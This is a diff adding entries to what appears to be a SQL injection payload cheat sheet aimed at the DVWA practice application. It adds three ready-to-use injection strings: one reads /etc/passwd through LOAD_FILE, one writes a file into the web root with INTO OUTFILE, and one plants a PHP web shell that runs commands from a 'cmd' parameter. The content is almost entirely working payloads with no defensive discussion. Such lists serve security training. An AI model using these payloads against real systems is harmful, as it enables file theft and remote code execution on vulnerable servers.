@@ -71,6 +71,28 @@ ps: This will divide by zero  if logged user is not "sa" or "dbo".
 
 _________________________________________________________________________
 
+** LFI via SQL injection**
+
+```
+1' or 1 UNION SELECT user, LOAD_FILE('/etc/passwd') from users #
+```
+_________________________________________________________________________
+
+**File Upload via SQL Injecion**
+
+```
+' union select user, 'testing file upload' into outfile '/var/www/html/DVWA-master/new_file.php' from users#
+```
+___________________________________________________________________________
+
+**RCE via SQL Injection**
+
+```
+ ' union select user, '<?php echo shell_exec($_GET[''cmd'']); ?>' into outfile '/var/www/html/DVWA-master/shell.php' from users#
+```
+
+
+
 
 # QUESTIONS
 
